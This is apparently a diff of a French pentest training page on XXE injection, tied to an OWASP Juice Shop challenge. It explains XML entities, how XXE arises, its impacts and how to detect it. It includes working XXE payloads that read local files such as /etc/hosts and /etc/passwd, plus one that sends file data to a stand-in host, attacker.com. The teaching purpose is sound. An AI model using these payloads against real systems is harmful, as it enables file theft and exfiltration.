@@ -5,29 +5,34 @@
 
 Une **XXE (XML External Entity Injection)** est une vulnérabilité qui survient lorsqu’une application traite des données XML sans désactiver les fonctionnalités avancées du parseur XML (eXtensible Markup Language), notamment la résolution d’entités externes. 
 
-Le XML est un métalangage de balisage, autrement dit, un moyen de formaliser du texte. Il est reconnaissable par son utilisation des chevrons et son extensibilité, permettant ainsi d’ajouter de nouvelles balises. Une entité est, globalement, l’équivalent XML d’une variable et permet de définir des éléments que l’on pourra placer ensuite ailleurs dans le code.
+> _**Zoom sur le XML**_
+>
+> Le XML est un métalangage de balisage, autrement dit, un moyen de formaliser du texte. Il est reconnaissable par son utilisation des chevrons et son extensibilité, permettant ainsi d’ajouter de nouvelles balises. Une entité est, globalement, l’équivalent XML d’une variable et permet de définir des > éléments que l’on pourra placer ensuite ailleurs dans le code.
+>
+> _**Exemple d'entité interne**_
+> ```xml
+> <?xml version="1.0"?> 
+> <!DOCTYPE message [ <!ENTITY signature "Cordialement, L'équipe Support"> ]> 
+> <message> 
+>     <body>Merci pour votre message.</body> 
+>     <footer>&signature;</footer> 
+> </message>
+> ```
+> _**Exemple d'entité externe qui pointe vers une ressource distante**_
+> ```xml
+> <?xml version="1.0"?> 
+> <!DOCTYPE note [ <!ENTITY externalText SYSTEM "http://example.com/message.txt"> ]> 
+> <note> 
+>      <title>Notification</title> 
+>      <content>&externalText;</content> 
+> </note>
+> ```
+> Lors du parsing, si les entités externes sont autorisées, le parseur va tenter de récupérer le contenu du fichier distant et l’insérer à la place de &externalText;.
 
-**Exemple d'entité interne**
-```xml
-<?xml version="1.0"?> 
-<!DOCTYPE message [ <!ENTITY signature "Cordialement, L'équipe Support"> ]> 
-<message> 
-    <body>Merci pour votre message.</body> 
-    <footer>&signature;</footer> 
-</message>
-```
-**Exemple d'entité externe qui pointe vers une ressource distante**
-```xml
-<?xml version="1.0"?> 
-<!DOCTYPE note [ <!ENTITY externalText SYSTEM "http://example.com/message.txt"> ]> 
-<note> 
-     <title>Notification</title> 
-     <content>&externalText;</content> 
-</note>
-```
+C’est exactement ce mécanisme — parfaitement légitime dans certains usages XML — qui devient problématique lorsqu’il est activé dans des contextes où l’utilisateur contrôle le contenu XML.
 
 Un attaquant peut alors injecter une entité XML pointant vers un fichier local, une ressource interne ou un service externe.  
-Lorsque le parseur tente de résoudre cette entité, il divulgue des informations sensibles ou interagit avec des systèmes internes.
+Lorsque le parseur tente de résoudre cette entité, il peut notamment divulguer des informations sensibles ou interagir avec des systèmes internes.
 
 ---
 
@@ -35,12 +40,10 @@ Lorsque le parseur tente de résoudre cette entité, il divulgue des information
 
 Une faille XXE apparaît lorsqu’une application :
 
-- utilise un parseur XML avec les paramètres par défaut (entités externes activées)  
-- accepte des fichiers XML fournis par l’utilisateur  
-- ne valide pas strictement la structure XML reçue  
-- ne désactive pas les déclarations `DOCTYPE`  
-- traite le XML côté serveur  
-- renvoie ou exploite le contenu du XML d’une manière observable  
+- accepte des fichiers XML fournis par l’utilisateur (via un upload par exemple ou un éditeur de texte)
+- ne valide pas strictement la structure XML reçue    
+- parse le contenu côté serveur  
+- utilise un parseur XML avec une configuration par défaut (autorisation de la définition et de l'utilisation d'entités notamment externes)  
 
 ---
 
@@ -48,7 +51,7 @@ Une faille XXE apparaît lorsqu’une application :
 
 Une XXE peut permettre :
 
-- la **divulgation de données confidentielles ou sensibles** comme la lecture de fichiers locaux (ex. `/etc/passwd`, logs, clés privées)  
+- la **divulgation (vol) de données confidentielles ou sensibles** comme la lecture de fichiers locaux (ex. `/etc/passwd`, logs, clés privées)  
 - un **déni de service** par sur-sollicitation de l'application (bombes XML)  
 - une **falsification des requêtes côté serveur (SSRF interne)** (scan de ports, accès à des services internes)  
 - une **exfiltration de données** vers un serveur externe  
@@ -60,12 +63,12 @@ Une XXE peut permettre :
 
 Pour identifier une attaque XXE dans une application, il faut analyser :
 
-- les fonctionnalités acceptant des **fichiers XML** (import/export, API SOAP…)  
-- les endpoints backend qui parsent du XML  
-- les bibliothèques utilisées pour le parsing  
+- les fonctionnalités acceptant des **fichiers XML** (import/export, API SOAP…) 
+- les réponses contenant des données provenant du XML soumis
+- les messages d’erreur retournés par le parseur XML 
+- les points de terminaison (endpoints) du backend qui parsent du XML  
+- les bibliothèques utilisées pour le parsing   
 - la présence de `DOCTYPE` dans les fichiers acceptés  
-- les messages d’erreur retournés par le parseur  
-- les réponses contenant des données provenant du XML soumis  
 
 ---
 
@@ -84,7 +87,7 @@ Exemple générique :
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE root [
-  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+  <!ENTITY xxe SYSTEM "file:///etc/hosts">
 ]>
 <root>
   <data>&xxe;</data>
@@ -112,7 +115,7 @@ Exemple générique :
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [
-  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+  <!ENTITY xxe SYSTEM "file:///etc/hosts">
 ]>
 <foo>&xxe;</foo>
 ```
@@ -130,7 +133,7 @@ Exemple générique :
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [
-  <!ENTITY xxe SYSTEM "http://attacker.com/?data=file:///etc/passwd">
+  <!ENTITY xxe SYSTEM "http://attacker.com/?data=file:///etc/hosts">
 ]>
 <foo>&xxe;</foo>
 ```
@@ -147,6 +150,7 @@ Exemple générique :
 # 🏱 Attendus du pentest
 
 ## 📣 Présentation du défi
+[Récupération de données sensibles](https://pwning.owasp-juice.shop/companion-guide/latest/part2/xxe.html#_retrieve_the_content_of_cwindowssystem_ini_or_etcpasswd_from_the_server)
 
 ## 🏆 Résolution du défi
 * 🔍 démarche d’exploitation (avec preuves/captures)
